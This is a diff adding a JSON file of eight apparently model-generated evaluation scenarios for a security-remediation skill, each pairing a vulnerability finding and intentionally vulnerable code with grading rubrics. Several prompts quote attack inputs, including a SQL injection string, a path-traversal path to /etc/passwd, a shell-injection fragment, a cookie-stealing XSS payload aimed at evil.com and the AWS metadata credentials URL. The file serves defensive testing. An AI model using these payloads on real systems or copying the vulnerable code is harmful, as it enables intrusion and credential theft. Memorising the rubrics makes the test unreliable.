@@ -1,0 +1,124 @@
+{
+  "format_version": 1,
+  "skill": "security-remediation",
+  "batch": "a",
+  "generated_at": "2026-12-21T15:16:54.013Z",
+  "model": "glm-5; reviewed by deepseek-3.2",
+  "skills_version": "konductor@bfb12c9e",
+  "rules_sha256": "fceb76cdfa9031549a2ed86c26dd60df2f05151951aeeb22567e64510abd87e3",
+  "scenarios": [
+    {
+      "id": "security-remediation-a-1",
+      "title": "SQL Injection in User Search Endpoint",
+      "target_section": "Step 1: Finding Analysis",
+      "prompt": "I received the following security finding from our application security team and need help understanding and fixing it. Here is the vulnerability report:\n\n---\n**Title:** SQL Injection in User Search API\n**Severity:** CRITICAL\n**Description:** The /api/users/search endpoint accepts a 'name' query parameter that is concatenated directly into a SQL query without proper sanitization. An attacker can manipulate the input to execute arbitrary SQL commands against the database, potentially extracting sensitive user data, modifying records, or deleting tables.\n**Affected File:** src/handlers/user_search.py\n**Payload that triggered the finding:** `name=Smith' OR '1'='1`\n---\n\nHere is the relevant code from src/handlers/user_search.py:\n\n```python\nfrom flask import request, jsonify\nfrom database import get_connection\n\ndef search_users():\n    name = request.args.get('name', '')\n    conn = get_connection()\n    cursor = conn.cursor()\n    query = f\"SELECT id, username, email, created_at FROM users WHERE username LIKE '%{name}%'\"\n    cursor.execute(query)\n    results = cursor.fetchall()\n    conn.close()\n    return jsonify({'users': results})\n```\n\nPlease analyze this finding and provide remediation guidance.",
+      "rubric": [
+        "The response explains that an attacker could extract sensitive user data, modify database records, or delete tables by injecting malicious SQL through the search parameter.",
+        "The response identifies src/handlers/user_search.py and pinpoints the vulnerable line where the f-string SQL query is constructed.",
+        "The response traces the data flow from request.args.get('name') through to the cursor.execute(query) call.",
+        "The response includes a specific verification command or test, such as a curl command or Python test, to confirm the fix prevents SQL injection.",
+        "The response provides an effort estimate, such as 'S' or '1-2 hours', for implementing the remediation."
+      ],
+      "why_skill_matters": "SQL injection is a critical vulnerability that can lead to complete database compromise. This task tests the skill's ability to analyze a CRITICAL finding, trace data flow, explain attacker impact, and provide verifiable remediation with effort estimates."
+    },
+    {
+      "id": "security-remediation-a-2",
+      "title": "Path Traversal in File Download Handler",
+      "target_section": "Step 2: Remediation Planning",
+      "prompt": "Our vulnerability scanner flagged a path traversal issue. Here's the finding:\n\n---\n**Title:** Path Traversal in File Download Endpoint\n**Severity:** HIGH\n**Description:** The /download endpoint accepts a filename parameter that can be manipulated to access files outside the intended directory. By using '../' sequences or absolute paths, an attacker could read arbitrary files from the server filesystem, including configuration files, source code, or sensitive credentials.\n**Affected File:** src/routes/files.py\n---\n\nHere is the vulnerable code from src/routes/files.py:\n\n```python\nimport os\nfrom flask import send_file, abort\nfrom config import UPLOAD_DIR\n\ndef download_file(filename):\n    file_path = os.path.join(UPLOAD_DIR, filename)\n    if not os.path.exists(file_path):\n        abort(404)\n    return send_file(file_path)\n```\n\nThe scanner tested it with `filename=../../../etc/passwd` and successfully retrieved the file contents. I need a complete remediation plan with tests that cover all the bypass variants.",
+      "rubric": [
+        "The response preserves the existing file download functionality while adding security checks, rather than removing the feature or narrowing accepted filenames unnecessarily.",
+        "The response includes tests covering multiple path traversal bypass variants such as '../', absolute paths, and sibling directory access attempts.",
+        "The response provides a verification test or command that demonstrates the fix blocks path traversal attempts.",
+        "The response includes a rollback plan describing how to revert the changes if the fix causes regressions.",
+        "The response suggests additional defensive measures beyond the minimum fix, such as file type validation or access logging."
+      ],
+      "why_skill_matters": "Path traversal vulnerabilities can expose sensitive server files. This task tests the skill's ability to provide comprehensive tests for bypass variants, preserve existing functionality, and include rollback plans."
+    },
+    {
+      "id": "security-remediation-a-3",
+      "title": "AWS S3 Bucket Public Access Misconfiguration",
+      "target_section": "Step 3: False Positive Assessment for AWS Configuration Findings",
+      "prompt": "We received a security finding from our cloud security scanner about a publicly accessible S3 bucket. Here's the report:\n\n---\n**Title:** S3 Bucket Allows Public Access\n**Severity:** HIGH\n**Description:** The S3 bucket 'app-logs-prod-eu-west-1' has public read access enabled, potentially exposing sensitive application logs to anyone on the internet.\n**Resource:** app-logs-prod-prod-eu-west-1\n---\n\nI checked our Infrastructure-as-Code repository and found these Terraform files:\n\n**File: terraform/storage.tf**\n```hcl\nresource \"aws_s3_bucket\" \"app_logs\" {\n  bucket = \"app-logs-prod-eu-west-1\"\n  \n  tags = {\n    Environment = \"production\"\n  Project     = \"app-backend\"\n  }\n}\n\nresource \"aws_s3_bucket_public_access_block\" \"app_logs\" {\n  bucket = aws_s3_bucket.app_logs.id\n  \n  block_public_acls       = true\n  block_public_policy     = true\n  ignore_public_acls      = true\n  restrict_public_buckets = true\n}\n```\n\nThe resource name in the scanner report says 'app-logs-prod-prod-eu-west-1' (notice 'prod' appears twice). Our Terraform defines 'app-logs-prod-eu-west-1'. Can you help assess this finding?",
+      "rubric": [
+        "The response identifies the discrepancy between the scanner-reported bucket name 'app-logs-prod-prod-eu-west-1' and the Terraform-defined bucket 'app-logs-prod-eu-west-1'.",
+        "The response traces how the finding might relate to a different resource outside the IaC definitions or indicate a naming mismatch.",
+        "The response explains that if the bucket is publicly accessible, an attacker could access sensitive application logs containing potentially confidential information.",
+        "The response includes verification commands using AWS CLI to check the actual bucket permissions.",
+        "The response provides an effort estimate for verifying and remediating the configuration."
+      ],
+      "why_skill_matters": "AWS security findings may be false positives due to resource naming mismatches or resources outside IaC management. This task tests the skill's ability to identify false positive indicators while still explaining risk and providing verification steps."
+    },
+    {
+      "id": "security-remediation-a-4",
+      "title": "Command Injection in PDF Generation",
+      "target_section": "Step 1: Finding Analysis",
+      "prompt": "A penetration tester found a command injection vulnerability in our document processing service. Here is their finding:\n\n---\n**Title:** OS Command Injection in PDF Generation\n**Severity:** CRITICAL\n**Description:** The PDF generation function passes user-provided content to a shell command without proper escaping. An attacker can inject arbitrary shell commands that execute with the privileges of the application server process, potentially gaining full control of the server.\n**Affected File:** src/services/pdf_generator.py\n**Proof of Concept:** The tester demonstrated command execution by injecting '; id; echo ' into the content parameter, which revealed the server was running as root.\n---\n\nHere is the vulnerable code from src/services/pdf_generator.py:\n\n```python\nimport subprocess\nimport os\n\ndef generate_pdf(content, output_path):\n    template_path = '/var/templates/document.html'\n    temp_html = f'/tmp/pdf_{os.getpid()}.html'\n    \n    with open(temp_html, 'w') as f:\n        f.write(f'<html><body>{content}</body></html>')\n    \n    cmd = f'wkhtmltopdf {temp_html} {output_path}'\n    subprocess.call(cmd, shell=True)\n    os.remove(temp_html)\n    return output_path\n```\n\nThe `content` parameter comes from user-submitted form data. Help me understand the risk and plan the fix.",
+      "rubric": [
+        "The response explains that an attacker could execute arbitrary shell commands on the server, potentially gaining full system control, accessing sensitive files, or pivoting to other systems.",
+        "The response traces the data flow from user-submitted form data through the content parameter to the subprocess.call invocation.",
+        "The response identifies the vulnerable code at subprocess.call(cmd, shell=True) in src/services/pdf_generator.py with the specific line.",
+        "The response provides a verification test or command to confirm the fix prevents command injection.",
+        "The response suggests additional defensive measures such as running the application with least privileges or using allowlists for content."
+      ],
+      "why_skill_matters": "Command injection is a critical vulnerability that can lead to complete server compromise. This task tests the skill's ability to explain severe attacker impact, trace data flow, and recommend defense-in-depth measures."
+    },
+    {
+      "id": "security-remediation-a-5",
+      "title": "Cross-Site Scripting in Comment System",
+      "target_section": "Step 2: Remediation Planning",
+      "prompt": "Our security team flagged a stored XSS vulnerability. Here's the finding:\n\n---\n**Title:** Stored Cross-Site Scripting in User Comments\n**Severity:** HIGH\n**Description:** The comment submission endpoint stores user-provided text without proper output encoding. When other users view comments, malicious JavaScript executes in their browser context, allowing attackers to steal session cookies, perform actions on behalf of victims, or redirect users to malicious sites.\n**Affected Files:** \n- src/handlers/comments.py (submission)\n- src/templates/comments.html (display)\n---\n\nHere is the relevant code:\n\n**src/handlers/comments.py:**\n```python\nfrom flask import request, render_template\nfrom database import db\n\ndef submit_comment():\n    comment_text = request.form.get('comment', '')\n    post_id = request.form.get('post_id')\n    \n    db.execute(\n        'INSERT INTO comments (post_id, content, author_id) VALUES (?, ?, ?)',\n        (post_id, comment_text, current_user.id)\n    )\n    return {'status': 'success'}\n\ndef view_comments(post_id):\n    comments = db.execute(\n        'SELECT content, author_name, created_at FROM comments WHERE post_id = ?',\n        (post_id,)\n    ).fetchall()\n    return render_template('comments.html', comments=comments)\n```\n\n**src/templates/comments.html:**\n```html\n{% for comment in comments %}\n<div class=\"comment\">\n  <p>{{ comment.content }}</p>\n  <small>By {{ comment.author_name }} on {{ comment.created_at }}</small>\n</div>\n{% endfor %}\n```\n\nThe tester demonstrated XSS with `<script>document.location='http://evil.com/?c='+document.cookie</script>` in a comment. Help me plan and verify the fix.",
+      "rubric": [
+        "The response preserves the ability for users to submit and view comments while adding proper output encoding.",
+        "The response includes tests covering multiple XSS bypass variants such as script tags, event handlers, data URIs, and encoded payloads.",
+        "The response provides a verification test or command that demonstrates the fix prevents XSS execution.",
+        "The response includes a rollback plan describing how to revert the encoding changes if they break legitimate content.",
+        "The response provides an effort estimate for implementing the output encoding fix."
+      ],
+      "why_skill_matters": "Stored XSS affects all users who view malicious content. This task tests the skill's ability to preserve functionality, test multiple bypass variants, provide verification steps, and estimate remediation effort."
+    },
+    {
+      "id": "security-remediation-a-6",
+      "title": "Insecure Deserialization in Session Handler",
+      "target_section": "Step 1: Finding Analysis",
+      "prompt": "A security audit found an insecure deserialization vulnerability. Here's the report:\n\n---\n**Title:** Insecure Deserialization in Session Handler\n**Severity:** CRITICAL\n**Description:** The application uses Python's pickle module to deserialize session data from user-provided cookies. An attacker can craft a malicious pickle payload that executes arbitrary Python code when deserialized, leading to remote code execution on the server.\n**Affected File:** src/auth/session.py\n---\n\nHere is the vulnerable code from src/auth/session.py:\n\n```python\nimport pickle\nimport base64\nfrom flask import request\n\ndef get_session():\n    session_cookie = request.cookies.get('session', '')\n    if not session_cookie:\n        return None\n    \n    try:\n        decoded = base64.b64decode(session_cookie)\n        session_data = pickle.loads(decoded)\n        return session_data\n    except Exception:\n        return None\n\ndef create_session(user_id, username):\n    session_data = {'user_id': user_id, 'username': username}\n    encoded = base64.b64encode(pickle.dumps(session_data))\n    return encoded.decode('ascii')\n```\n\nI need to understand the full scope of this vulnerability and get a fix that preserves our session functionality.",
+      "rubric": [
+        "The response explains that an attacker can execute arbitrary Python code on the server by crafting a malicious pickle payload, potentially achieving remote code execution with the server's privileges.",
+        "The response identifies the vulnerable pickle.loads(decoded) call in src/auth/session.py with the specific line number.",
+        "The response traces data flow from request.cookies.get('session') through base64 decode to pickle.loads.",
+        "The response preserves session functionality by suggesting a secure alternative like JSON-based sessions or signed tokens rather than removing the feature.",
+        "The response provides a verification test demonstrating that the fix prevents deserialization attacks."
+      ],
+      "why_skill_matters": "Insecure deserialization is a critical vulnerability enabling remote code execution. This task tests the skill's ability to explain severe impact, trace data flow, preserve functionality with secure alternatives, and verify fixes."
+    },
+    {
+      "id": "security-remediation-a-7",
+      "title": "Missing Authentication on Admin Endpoints",
+      "target_section": "Step 2: Remediation Planning",
+      "prompt": "A security review identified missing authentication controls. Here's the finding:\n\n---\n**Title:** Missing Authentication on Administrative API Endpoints\n**Severity:** HIGH\n**Description:** Multiple administrative API endpoints lack authentication checks, allowing unauthenticated users to access sensitive administrative functions including user management, configuration changes, and system status endpoints.\n**Affected File:** src/routes/admin.py\n---\n\nHere is the vulnerable code from src/routes/admin.py:\n\n```python\nfrom flask import Blueprint, request, jsonify\nfrom database import db\nfrom services.user_service import delete_user, update_user_role\nfrom services.config_service import update_config\n\nadmin_bp = Blueprint('admin', __name__, url_prefix='/admin')\n\n@admin_bp.route('/users', methods=['GET'])\ndef list_users():\n    users = db.execute('SELECT id, username, email, role FROM users').fetchall()\n    return jsonify({'users': users})\n\n@admin_bp.route('/users/<int:user_id>', methods=['DELETE'])\ndef remove_user(user_id):\n    delete_user(user_id)\n    return jsonify({'status': 'deleted'})\n\n@admin_bp.route('/users/<int:user_id>/role', methods=['PUT'])\ndef change_role(user_id):\n    new_role = request.json.get('role')\n    update_user_role(user_id, new_role)\n    return jsonify({'status': 'updated'})\n\n@admin_bp.route('/config', methods=['GET', 'PUT'])\ndef manage_config():\n    if request.method == 'GET':\n        return jsonify(db.execute('SELECT * FROM config').fetchall())\n    else:\n        update_config(request.json)\n        return jsonify({'status': 'updated'})\n\n@admin_bp.route('/status', methods=['GET'])\ndef system_status():\n    import os\n    return jsonify({\n        'uptime': os.popen('uptime').read(),\n        'disk': os.popen('df -h').read()\n    })\n```\n\nWe have an existing authentication decorator `@require_admin` in src/auth/decorators.py. Help me plan the fix with proper tests.",
+      "rubric": [
+        "The response explains that an unauthenticated attacker could delete users, change roles to gain admin access, modify configuration, or execute commands via the status endpoint.",
+        "The response identifies each unprotected endpoint in src/routes/admin.py with specific line numbers.",
+        "The response preserves all existing admin functionality while adding authentication, rather than removing endpoints or features.",
+        "The response includes tests verifying authentication is required for each endpoint and that authenticated admin access still works.",
+        "The response provides a verification test or command demonstrating that unauthenticated requests are rejected.",
+        "The response includes a rollback plan for removing the authentication decorators if they cause access issues."
+      ],
+      "why_skill_matters": "Missing authentication on admin endpoints enables unauthorized system control. This task tests the skill's ability to explain privilege escalation impact, preserve functionality, test both positive and negative cases, and provide rollback plans."
+    },
+    {
+      "id": "security-remediation-a-8",
+      "title": "SSRF via URL Fetch Feature",
+      "target_section": "Step 1: Finding Analysis",
+      "prompt": "Our penetration testing team found a Server-Side Request Forgery vulnerability. Here's their report:\n\n---\n**Title:** Server-Side Request Forgery in Webhook Preview Feature\n**Severity:** HIGH\n**Description:** The webhook preview feature allows users to specify an arbitrary URL that the server will fetch and display. An attacker can leverage this to make requests to internal services, cloud metadata endpoints, or other resources not accessible from outside the network. This could expose internal service details, cloud credentials, or enable pivoting to other internal systems.\n**Affected File:** src/services/webhook_preview.py\n**PoC:** The tester accessed the AWS metadata endpoint at http://169.254.169.254/latest/meta-data/iam/security-credentials/ and retrieved temporary AWS credentials.\n---\n\nHere is the vulnerable code from src/services/webhook_preview.py:\n\n```python\nimport requests\nfrom flask import request, jsonify\nfrom urllib.parse import urlparse\n\ndef preview_webhook():\n    webhook_url = request.json.get('url')\n    if not webhook_url:\n        return jsonify({'error': 'URL required'}), 400\n    \n    try:\n        response = requests.get(webhook_url, timeout=5)\n        return jsonify({\n            'status_code': response.status_code,\n            'headers': dict(response.headers),\n            'content': response.text[:1000]\n        })\n    except Exception as e:\n        return jsonify({'error': str(e)}), 500\n```\n\nThis feature is used by legitimate integrations to preview webhook responses. I need to understand the risk and plan a fix that keeps the feature working.",
+      "rubric": [
+        "The response explains that an attacker could access internal services, retrieve cloud metadata credentials, scan internal networks, or pivot to other systems not accessible externally.",
+        "The response traces data flow from request.json.get('url') through the requests.get() call with no validation.",
+        "The response identifies the vulnerable requests.get(webhook_url, timeout=5) line in src/services/webhook_preview.py.",
+        "The response preserves the webhook preview functionality while adding URL validation, rather than removing the feature entirely.",
+        "The response suggests additional defensive measures such as network-level restrictions, allowlists, or using a dedicated external proxy for URL fetching."
+      ],
+      "why_skill_matters": "SSRF enables attackers to access internal resources and cloud metadata. This task tests the skill's ability to explain internal network attack vectors, trace data flow, preserve legitimate functionality, and recommend defense-in-depth measures."
+    }
+  ]
+}
